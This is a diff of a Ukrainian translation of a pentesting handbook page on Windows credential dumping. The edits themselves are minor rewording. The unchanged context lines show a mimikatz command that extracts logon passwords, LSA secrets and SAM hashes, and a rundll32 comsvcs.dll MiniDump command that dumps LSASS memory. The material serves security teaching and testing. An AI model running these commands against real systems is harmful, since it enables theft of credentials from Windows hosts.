@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Дізнайтеся більше про можливості Mimikatz на** [**цій сторінці**](credentials-mimikatz.md).
+**Дізнайтеся, що ще може робити Mimikatz, на** [**цій сторінці**](credentials-mimikatz.md).
 
 ### <span class="translation-source-anchor" id="invoke-mimikatz"></span>Запуск Mimikatz
 
@@ -94,7 +94,7 @@ DLL-бібліотека з назвою **comsvcs.dll** , розташован�
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**Цей процес можна автоматизувати за допомогою** [**lssasy**](https://github.com/Hackndo/lsassy).
+**Ви можете автоматизувати цей процес за допомогою** [**lssasy**](https://github.com/Hackndo/lsassy).
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Створення дампа lsass за допомогою диспетчера завдань**
 
@@ -568,7 +568,7 @@ NCryptSignHash(...)
 - [2] [0xdf – HTB/VulnLab JobTwo: фішинг через макрос Word VBA і SMTP → розшифрування облікових даних hMailServer → Veeam CVE-2023-27532 для отримання SYSTEM](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
 - [3] [Check Point Research — Усередині Ink Dragon: розкриття ретрансляційної мережі та внутрішньої будови прихованої наступальної операції](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
 - [4] [Unit 42 – Передай ключ доступу: нова поверхня атаки в безпарольній автентифікації](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
-- [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
+- [5] [Chromium — `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
 - [6] [Microsoft – `NCryptCreatePersistedKey` / сховище ключів CNG](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
 - [7] [0xWord – Злам Windows: атаки на системи та мережі Microsoft](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
 - [8] [Як насправді працює сховище даних Active Directory: що всередині NTDS.dit (частина 1)](https://blog.chrisse.se/?p=762)
